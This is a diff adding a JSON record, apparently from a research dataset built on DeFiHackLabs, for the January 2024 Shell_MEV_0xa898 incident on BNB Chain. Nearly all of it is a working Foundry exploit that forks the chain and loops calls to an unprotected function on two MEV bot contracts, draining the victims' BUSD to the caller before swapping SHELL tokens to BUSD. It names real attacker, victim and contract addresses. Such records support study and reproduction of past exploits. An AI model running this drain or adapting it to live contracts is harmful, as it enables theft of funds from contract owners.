@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240101_shellmev0xa8",
+  "slug": "shellmev0xa898_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Shell_MEV_0xa898",
+  "attack_date": "2024-01-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Shell_MEV_0xa898 - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\n// @KeyInfo - Total Lost : ~1000 $BUSD\n// Attacker : https://bscscan.com/address/0x835b45d38cbdccf99e609436ff38e31ac05bc502\n// Attack Contract : https://bscscan.com/address/0xd66a43d0a3e853b98d14268e240cf973e3fa986e\n// Vulnerable Contract : https://bscscan.com/address/0xa898b78b7cbbabacf9d179c4c46c212c0ac66f46\n// Attack Tx : https://bscscan.com/tx/0x24f114c0ef65d39e0988d164e052ce8052fe4a4fd303399a8c1bb855e8da01e9\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ncontract ContractTest is Test {\n    event TokenBalance(string key, uint256 val);\n\n    IERC20 SHELL = IERC20(0x5Df670150Be23c7BCF764E57F24D46BA88dCa621);\n    IERC20 BUSD = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IPancakeRouter Router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    address Victim1 = 0x100006d330F46e8f60359aFE62C29714e5D8438C;\n    address Victim2 = 0xf5339777FE60a597316ad0B9Ed8A2b0444cF8317;\n\n    address Robot1 = 0xa898b78B7cbBabacf9d179C4C46c212c0aC66F46;\n    address Robot2 = 0x923AA7C73909b21CF0854904dF2fA2394087f818;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 35_273_751 - 1);\n        vm.label(address(Victim1), \"Victim1\");\n        vm.label(address(Victim2), \"Victim2\");\n        vm.label(address(Robot1), \"Robot1\");\n        vm.label(address(Robot2), \"Robot2\");\n    }\n\n    function testExploit() public {\n        BUSD.transfer(address(0x000000000000000000000000000000000000dEaD), BUSD.balanceOf(address(this)));\n        emit log_named_uint(\"Attacker BUSD balance before attack\", BUSD.balanceOf(address(this)));\n        SHELL.approve(address(Router), type(uint256).max);\n        while (BUSD.balanceOf(Victim1) > 10 * 1e18) {\n            Robot1.call(\n                abi.encodeWithSelector(\n                    bytes4(0x5f90d725), Victim2, Victim1, address(this), BUSD.balanceOf(address(Victim1)), 100, 360\n                )\n            );\n        }\n        while (BUSD.balanceOf(Victim2) > 10 * 1e18) {\n            Robot2.call(\n                abi.encodeWithSelector(\n                    bytes4(0x5f90d725), Victim2, Victim2, address(this), BUSD.balanceOf(address(Victim2)), 100, 360\n                )\n            );\n        }\n\n        TOKENTOBUSD();\n        emit log_named_uint(\"Attacker BUSD balance before attack\", BUSD.balanceOf(address(this)));\n    }\n\n    function TOKENTOBUSD() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(SHELL);\n        path[1] = address(BUSD);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            SHELL.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    fallback() external payable {}\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-01/Shell_MEV_0xa898_exp.sol",
+    "is_unlisted": true
+  }
+}
